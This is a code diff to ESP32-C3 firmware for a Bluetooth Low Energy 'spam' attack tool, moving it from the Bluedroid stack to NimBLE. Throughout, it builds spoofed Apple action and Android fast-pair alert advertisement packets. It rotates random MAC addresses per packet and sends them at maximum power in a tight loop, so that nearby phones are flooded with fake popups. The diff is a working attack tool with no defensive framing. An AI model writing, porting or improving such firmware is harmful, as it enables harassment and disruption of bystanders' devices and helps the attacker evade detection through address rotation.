@@ -2,11 +2,8 @@
 #include <Wire.h>
 #include <U8g2lib.h>
 #include <Preferences.h>
-#include <esp_mac.h>
+#include <NimBLEDevice.h>
 #include <esp_system.h>
-#include <esp_bt.h>
-#include <esp_bt_main.h>
-#include <esp_gap_ble_api.h>
 
 // ============================================================================
 // Pin Hardware (ESP32-C3)
@@ -44,8 +41,8 @@ enum BleSpamMacRandMode {
 };
 
 struct BleSpamConfig {
-    uint32_t adv_ms = 20;
-    uint32_t gap_ms = 5;
+    uint32_t adv_ms = 40;
+    uint32_t gap_ms = 10;
     BleSpamTxPower tx_power = BLE_SPAM_TX_MAX;
     BleSpamMacRandMode mac_rand_mode = BLE_SPAM_MAC_EVERY_1;
 };
@@ -122,17 +119,13 @@ static DebouncedBtn btnConfirm{PIN_BTN_CONFIRM};
 static BleSpamConfig gCfg;
 static uint64_t rngState = 0;
 
-static uint8_t  pktBuf[31];
-static size_t   pktLen = 0;
+static uint8_t pktBuf[31];
+static size_t pktLen = 0;
 static BleSpamAttackType gCurType = BLE_SPAM_ATTACK_ANDROID_ALERT;
-static int      gCurDev = 0;
+static int gCurDev = 0;
 
-static esp_ble_adv_params_t advParams;
-
-enum TxState { TX_IDLE, TX_STOP_MAC, TX_STOP, TX_CFG, TX_START, TX_ONAIR };
-static volatile TxState txState = TX_IDLE;
-static volatile bool sAdvRunning = false;
-static volatile bool sStopEndsCycle = false;
+static NimBLEAdvertising *pAdv = nullptr;
+static bool sAdvRunning = false;
 
 static uint64_t nextRand64() {
     if (rngState == 0) {
@@ -153,7 +146,7 @@ static void fastRandomMac(uint8_t mac[6]) {
     mac[2] = (uint8_t)(r1 >> 16);
     mac[3] = (uint8_t)(r1 >> 24);
     mac[4] = (uint8_t)(r2 & 0xFF);
-    mac[5] = (uint8_t)(r2 >> 8);
+    mac[5] = ((uint8_t)(r2 >> 8)) | 0xC0; // Static random address
 }
 
 static const char *txLabel(BleSpamTxPower p) {
@@ -165,12 +158,12 @@ static const char *txLabel(BleSpamTxPower p) {
     }
 }
 
-static esp_power_level_t txToEspLevel(BleSpamTxPower p) {
+static int txToNimbleDbm(BleSpamTxPower p) {
     switch (p) {
-        case BLE_SPAM_TX_MAX: return ESP_PWR_LVL_P21;
-        case BLE_SPAM_TX_HIGH: return ESP_PWR_LVL_P9;
-        case BLE_SPAM_TX_MEDIUM: return ESP_PWR_LVL_P6;
-        default: return ESP_PWR_LVL_P3;
+        case BLE_SPAM_TX_MAX:    return 9;
+        case BLE_SPAM_TX_HIGH:   return 6;
+        case BLE_SPAM_TX_MEDIUM: return 3;
+        default:                 return 0;
     }
 }
 
@@ -239,8 +232,8 @@ static BleSpamConfig loadConfig() {
     BleSpamConfig c;
     Preferences prefs;
     if (prefs.begin("ble_spam", true)) {
-        c.adv_ms = constrain(prefs.getUInt("adv_ms", 20), 5, 2000);
-        c.gap_ms = constrain(prefs.getUInt("gap_ms", 5), 0, 2000);
+        c.adv_ms = constrain(prefs.getUInt("adv_ms", 40), 10, 2000);
+        c.gap_ms = constrain(prefs.getUInt("gap_ms", 10), 0, 2000);
         c.tx_power = (BleSpamTxPower)constrain(prefs.getUChar("tx", BLE_SPAM_TX_MAX), 0, 3);
         c.mac_rand_mode = (BleSpamMacRandMode)constrain(prefs.getUChar("mac", BLE_SPAM_MAC_EVERY_1), 0, 7);
         prefs.end();
@@ -260,15 +253,8 @@ static void saveConfig(const BleSpamConfig &c) {
 }
 
 // ============================================================================
-// BLE mentah (Bluedroid GAP)
+// Payload
 // ============================================================================
-static void applyRandomAddr() {
-    uint8_t mac[6];
-    fastRandomMac(mac);
-    mac[5] |= 0xC0;                       // paksa jadi random static address
-    esp_ble_gap_set_rand_addr(mac);
-}
-
 static size_t buildPayload() {
     uint8_t *p = pktBuf;
     size_t i = 0;
@@ -299,7 +285,7 @@ static size_t buildPayload() {
             esp_fill_random(p + i, 3); i += 3;
             p[i++] = 0x00; p[i++] = 0x00;
             esp_fill_random(p + i, 16); i += 16;
-            break;                                    // 31 byte, tanpa flags
+            break;
         }
         case BLE_SPAM_ATTACK_APPLE_ACTION: {
             p[i++] = 0x02; p[i++] = 0x01; p[i++] = 0x06;
@@ -311,10 +297,10 @@ static size_t buildPayload() {
             break;
         }
         case BLE_SPAM_ATTACK_ANDROID_ALERT: {
-            p[i++] = 0x02; p[i++] = 0x01; p[i++] = 0x06;   // flags
+            p[i++] = 0x02; p[i++] = 0x01; p[i++] = 0x06;
             uint32_t model = android_models[esp_random() % android_models_count];
-            p[i++] = 0x06; p[i++] = 0x16;                   // svc data 16-bit
-            p[i++] = 0x2C; p[i++] = 0xFE;                   // 0xFE2C (little endian)
+            p[i++] = 0x06; p[i++] = 0x16;
+            p[i++] = 0x2C; p[i++] = 0xFE;
             p[i++] = (uint8_t)(model >> 16);
             p[i++] = (uint8_t)(model >> 8);
             p[i++] = (uint8_t)model;
@@ -354,80 +340,59 @@ static size_t buildPayload() {
     return i;
 }
 
-static void gapCallback(esp_gap_ble_cb_event_t event, esp_ble_gap_cb_param_t *param) {
-    switch (event) {
-        case ESP_GAP_BLE_ADV_DATA_RAW_SET_COMPLETE_EVT:
-            if (txState == TX_CFG) {
-                txState = TX_START;
-                if (esp_ble_gap_start_advertising(&advParams) != ESP_OK) {
-                    txState = TX_IDLE;
-                }
-            }
-            break;
-
-        case ESP_GAP_BLE_ADV_START_COMPLETE_EVT:
-            if (param->adv_start_cmpl.status == ESP_BT_STATUS_SUCCESS) {
-                sAdvRunning = true;
-                txState = TX_ONAIR;
-            } else {
-                sAdvRunning = false;
-                txState = TX_IDLE;
-            }
-            break;
-
-        case ESP_GAP_BLE_ADV_STOP_COMPLETE_EVT: {
-            sAdvRunning = false;
-            bool endCycle = sStopEndsCycle;
-            sStopEndsCycle = false;
-            if (endCycle) {
-                txState = TX_IDLE;
-            } else {
-                if (txState == TX_STOP_MAC) applyRandomAddr();
-                buildPayload();
-                txState = TX_CFG;
-                if (esp_ble_gap_config_adv_data_raw(pktBuf, pktLen) != ESP_OK) txState = TX_IDLE;
-            }
-            break;
-        }
-        default: break;
-    }
+// ============================================================================
+// NimBLE
+// ============================================================================
+static void applyRandomAddrNimble() {
+    uint8_t mac[6];
+    fastRandomMac(mac);
+    NimBLEDevice::setOwnAddr(NimBLEAddress(mac, BLE_ADDR_RANDOM));
 }
 
 static bool bleBegin() {
-    esp_bt_controller_mem_release(ESP_BT_MODE_CLASSIC_BT);
+    NimBLEDevice::init("");
+    NimBLEDevice::setPower(txToNimbleDbm(gCfg.tx_power));
+    applyRandomAddrNimble();
 
-    esp_bt_controller_config_t btCfg = BT_CONTROLLER_INIT_CONFIG_DEFAULT();
-    if (esp_bt_controller_init(&btCfg) != ESP_OK) return false;
-    if (esp_bt_controller_enable(ESP_BT_MODE_BLE) != ESP_OK) return false;
-    if (esp_bluedroid_init() != ESP_OK) return false;
-    if (esp_bluedroid_enable() != ESP_OK) return false;
+    pAdv = NimBLEDevice::getAdvertising();
+    if (!pAdv) return false;
 
-    esp_ble_gap_register_callback(gapCallback);
-    esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_ADV, txToEspLevel(gCfg.tx_power));
-
-    memset(&advParams, 0, sizeof(advParams));
-    advParams.adv_int_min       = 0x20;                 // 20 ms
-    advParams.adv_int_max       = 0x20;
-    advParams.adv_type          = ADV_TYPE_IND;         // connectable + scannable
-    advParams.own_addr_type     = BLE_ADDR_TYPE_RANDOM;
-    advParams.channel_map       = ADV_CHNL_ALL;
-    advParams.adv_filter_policy = ADV_FILTER_ALLOW_SCAN_ANY_CON_ANY;
-
-    txState = TX_IDLE;
+    uint16_t intervalUnits = (uint16_t)constrain((gCfg.adv_ms * 1000UL) / 625UL, 32UL, 1600UL);
+    pAdv->setAdvertisementType(BLE_GAP_CONN_MODE_UND);
+    pAdv->setMinInterval(intervalUnits);
+    pAdv->setMaxInterval(intervalUnits);
     sAdvRunning = false;
-    sStopEndsCycle = false;
     return true;
 }
 
 static void bleEnd() {
-    if (sAdvRunning) esp_ble_gap_stop_advertising();
-    delay(50);
-    esp_bluedroid_disable();
-    esp_bluedroid_deinit();
-    esp_bt_controller_disable();
-    esp_bt_controller_deinit();
+    if (pAdv && sAdvRunning) {
+        pAdv->stop();
+    }
+    NimBLEDevice::deinit(true);
+    pAdv = nullptr;
     sAdvRunning = false;
-    txState = TX_IDLE;
+}
+
+static bool sendOneAdvPacket(bool rotateMac) {
+    if (!pAdv) return false;
+    if (sAdvRunning) {
+        pAdv->stop();
+        sAdvRunning = false;
+    }
+    if (rotateMac) {
+        applyRandomAddrNimble();
+    }
+    buildPayload();
+    if (pktLen == 0) return false;
+
+    NimBLEAdvertisementData advData;
+    advData.addData(pktBuf, pktLen);
+    pAdv->setAdvertisementData(advData);
+
+    if (!pAdv->start()) return false;
+    sAdvRunning = true;
+    return true;
 }
 
 // ============================================================================
@@ -518,7 +483,7 @@ static bool configScreen(const BleSpamSelection &sel) {
         else if (ev == BTN_UP || ev == BTN_DOWN) {
             int dir = (ev == BTN_UP) ? 1 : -1;
             if (!editing) cursor = (cursor + 5 + dir) % 5;
-            else if (cursor == 0) gCfg.adv_ms = constrain((int32_t)gCfg.adv_ms + dir * 5, 5, 2000);
+            else if (cursor == 0) gCfg.adv_ms = constrain((int32_t)gCfg.adv_ms + dir * 5, 10, 2000);
             else if (cursor == 1) gCfg.gap_ms = constrain((int32_t)gCfg.gap_ms + dir * 5, 0, 2000);
             else if (cursor == 2) gCfg.tx_power = (BleSpamTxPower)((((int)gCfg.tx_power + dir) % 4 + 4) % 4);
             else if (cursor == 3) gCfg.mac_rand_mode = (BleSpamMacRandMode)((((int)gCfg.mac_rand_mode + dir) % 8 + 8) % 8);
@@ -542,48 +507,39 @@ static void runSpam(const BleSpamSelection &sel) {
     }
 
     uint32_t pktCounter = 0, sent = 0, winPkts = 0;
-    uint32_t winStart = millis(), lastUi = 0, advStop = 0, nextSend = 0;
-    bool macInit = false, blink = false;
+    uint32_t winStart = millis(), lastUi = 0, phaseDeadline = 0;
+    bool onAir = false, macInit = false, blink = false;
     float pktPerSec = 0.0f;
 
     while (true) {
         uint32_t now = millis();
         if (pollButtons() == BTN_BACK) break;
 
-        switch (txState) {
-            case TX_IDLE:
-                if ((int32_t)(now - nextSend) >= 0) {
-                    uint32_t div = macDivisor(gCfg.mac_rand_mode);
-                    bool newMac = (gCfg.mac_rand_mode != BLE_SPAM_MAC_OFF) &&
-                                  (!macInit || (div > 0 && pktCounter % div == 0));
-                    buildPayload();
+        if (!onAir) {
+            if ((int32_t)(now - phaseDeadline) >= 0) {
+                uint32_t div = macDivisor(gCfg.mac_rand_mode);
+                bool rotateMac = (gCfg.mac_rand_mode != BLE_SPAM_MAC_OFF) &&
+                                 (!macInit || (div > 0 && (pktCounter % div == 0)));
+                if (sendOneAdvPacket(rotateMac)) {
+                    macInit = true;
                     pktCounter++;
-                    if (sAdvRunning) {
-                        sStopEndsCycle = false;
-                        txState = newMac ? TX_STOP_MAC : TX_STOP;
-                        esp_ble_gap_stop_advertising();
-                    } else {
-                        if (newMac || !macInit) { applyRandomAddr(); macInit = true; }
-                        txState = TX_CFG;
-                        if (esp_ble_gap_config_adv_data_raw(pktBuf, pktLen) != ESP_OK) txState = TX_IDLE;
-                    }
+                    onAir = true;
+                    phaseDeadline = now + gCfg.adv_ms;
+                } else {
+                    phaseDeadline = now + 50;
                 }
-                break;
-
-            case TX_ONAIR:
-                if ((int32_t)(now - advStop) >= 0) {
-                    sent++; winPkts++;
-                    sStopEndsCycle = true;
-                    txState = TX_STOP;
-                    esp_ble_gap_stop_advertising();
+            }
+        } else {
+            if ((int32_t)(now - phaseDeadline) >= 0) {
+                if (pAdv && sAdvRunning) {
+                    pAdv->stop();
+                    sAdvRunning = false;
                 }
-                break;
-
-            default: break;
-        }
-
-        if (txState == TX_IDLE && sStopEndsCycle == false && nextSend == 0) {
-            nextSend = millis() + 1;
+                sent++;
+                winPkts++;
+                onAir = false;
+                phaseDeadline = now + gCfg.gap_ms;
+            }
         }
 
         if (now - winStart >= 500) { pktPerSec = winPkts / 0.5f; winPkts = 0; winStart = now; }
